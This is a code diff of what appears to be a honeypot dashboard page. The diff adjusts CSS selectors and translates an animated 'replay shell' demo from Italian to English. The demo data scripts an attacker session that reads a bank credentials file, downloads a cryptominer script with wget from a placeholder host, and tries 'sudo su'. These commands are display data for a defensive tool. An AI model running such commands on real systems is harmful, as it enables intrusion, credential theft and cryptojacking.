@@ -92,8 +92,8 @@ header .wrap{display:flex;flex-wrap:wrap;align-items:center;justify-content:spac
 <style>
 .term{background:#030207;border:1px solid var(--line);padding:14px;font-size:13px;height:280px;overflow:hidden;white-space:pre-wrap}
 .term .p{color:var(--rd)}.term .o{color:#9fb3c8}.term .c{color:var(--yl)}
-.ctry div{display:grid;grid-template-columns:7em minmax(0,1fr) 3em;align-items:center;gap:10px;margin-bottom:8px;font-size:15px}
-.ctry span:last-child{text-align:end;color:var(--dim)}
+#ctry>div{display:grid;grid-template-columns:7em minmax(0,1fr) 3em;align-items:center;gap:10px;margin-bottom:8px;font-size:15px}
+#ctry>div>span:last-child{text-align:end;color:var(--dim)}
 </style>
 <section class="wrap row">
   <div class="box">
@@ -207,7 +207,7 @@ const onEvent=(e,count)=>{
 };
 
 /* ---------- replay shell ---------- */
-const DEMO_REPLAY=[{cmd:'uname -a',out:'Linux backup-gestionale 5.15.0-91-generic x86_64 GNU/Linux'},{cmd:'ls /srv/fatture',out:'2024_Q1.zip  2024_Q2.zip  clienti_vip.xlsx  credenziali_banca.txt'},{cmd:'cat credenziali_banca.txt',out:'user: amministrazione  pass: Prim4vera!2024'},{cmd:'wget http://xx.xx.xx.xx/xmrig.sh',out:'Connecting... 0.3 KB/s  [=>        ] 2%  ETA 6h 12m'},{cmd:'sudo su',out:'[sudo] password for admin: \nSorry, try again.'}];
+const DEMO_REPLAY=[{cmd:'uname -a',out:'Linux backup-office 5.15.0-91-generic x86_64 GNU/Linux'},{cmd:'ls /srv/invoices',out:'2024_Q1.zip  2024_Q2.zip  vip_clients.xlsx  bank_credentials.txt'},{cmd:'cat /srv/invoices/bank_credentials.txt',out:'office home banking - user: accounting  pass: Spr1ngtime!2024'},{cmd:'wget http://xx.xx.xx.xx/xmrig.sh',out:'Connecting... 0.3 KB/s  [=>        ] 2%  ETA 6h 12m'},{cmd:'sudo su',out:'[sudo] password for admin: \nSorry, try again.'}];
 let replay=DEMO_REPLAY,replayIp='',gen=0;
 const term=$('term');
 const wait=ms=>new Promise(r=>setTimeout(r,ms));
@@ -217,7 +217,7 @@ const play=async()=>{
     term.innerHTML='';
     if(replayIp){const h=document.createElement('span');h.className='o';h.textContent=`>> session from ${replayIp}\n`;term.append(h)}
     for(const {cmd,out} of replay){
-      for(const [k,t,sp] of [['p','root@backup-gestionale:~# ',0],['c',cmd+'\n',60],['o',out+'\n',6]]){
+      for(const [k,t,sp] of [['p','root@backup-office:~# ',0],['c',cmd+'\n',60],['o',out+'\n',6]]){
         const s=document.createElement('span');s.className=k;term.append(s);
         if(!sp)s.textContent=t;else for(const ch of t){if(my!==gen)return;s.textContent+=ch;await wait(sp)}
         term.scrollTop=term.scrollHeight;
